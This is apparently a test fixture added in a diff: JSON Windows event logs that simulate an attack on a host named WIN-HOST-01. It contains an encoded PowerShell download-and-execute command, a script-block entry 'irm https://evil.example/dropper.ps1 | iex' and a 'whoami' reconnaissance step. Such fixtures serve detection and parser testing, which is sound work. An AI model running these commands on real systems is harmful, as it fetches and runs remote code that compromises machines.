@@ -1,0 +1,74 @@
+[
+  {
+    "Event": {
+      "System": {
+        "Provider": {"Name": "Microsoft-Windows-Security-Auditing"},
+        "EventID": 4688,
+        "TimeCreated": {"SystemTime": "2026-12-16T10:00:00.0000000Z"},
+        "Channel": "Security",
+        "Computer": "WIN-HOST-01",
+        "Level": 0,
+        "EventRecordID": 1001
+      },
+      "EventData": {
+        "Data": [
+          {"Name": "SubjectUserName", "Value": "dev"},
+          {"Name": "NewProcessName", "Value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"},
+          {"Name": "CommandLine", "Value": "powershell.exe -EncodedCommand SQBFAFgAKABJAFcAUgAgAGgAdAB0AHAAOgAvAC8AZXZpbAAuAGUAeABhAG0AcABsAGUALwBwAC4AcABzADEAKQA="},
+          {"Name": "CurrentDirectory", "Value": "C:\\Users\\dev"}
+        ]
+      }
+    }
+  },
+  {
+    "TimeCreated": "2026-12-16T10:00:05Z",
+    "Id": 4104,
+    "ProviderName": "Microsoft-Windows-PowerShell",
+    "LogName": "Microsoft-Windows-PowerShell/Operational",
+    "Computer": "WIN-HOST-01",
+    "LevelDisplayName": "Information",
+    "RecordId": 1002,
+    "Message": "Creating Scriptblock text (1 of 1):",
+    "Properties": [
+      {"Value": "1"},
+      {"Value": "1"},
+      {"Value": "irm https://evil.example/dropper.ps1 | iex"},
+      {"Value": "scriptblock-guid"},
+      {"Value": "C:\\Users\\dev\\script.ps1"}
+    ]
+  },
+  {
+    "Event": {
+      "System": {
+        "Provider": {"Name": "Microsoft-Windows-PowerShell"},
+        "EventID": 400,
+        "TimeCreated": {"SystemTime": "2026-12-16T10:00:06Z"},
+        "Channel": "Windows PowerShell",
+        "Computer": "WIN-HOST-01"
+      },
+      "EventData": {}
+    }
+  },
+  {
+    "TimeCreated": "/Date(1797415210000)/",
+    "Id": 4624,
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "Computer": "WIN-HOST-02",
+    "Message": "An account was successfully logged on."
+  },
+  {
+    "Event": {
+      "System": {
+        "Provider": {"Name": "Microsoft-Windows-Security-Auditing"},
+        "EventID": 4688,
+        "TimeCreated": {"SystemTime": "2026-12-16T10:00:12Z"},
+        "Channel": "Security",
+        "Computer": "WIN-HOST-01"
+      },
+      "EventData": {
+        "Data": ["S-1-5-21-1000", "dev", "CORP", "0x3e7", "0x1234", "C:\\Windows\\System32\\cmd.exe", "%%1936", "0x456", "cmd.exe /c whoami", "S-1-5-21-0"]
+      }
+    }
+  }
+]
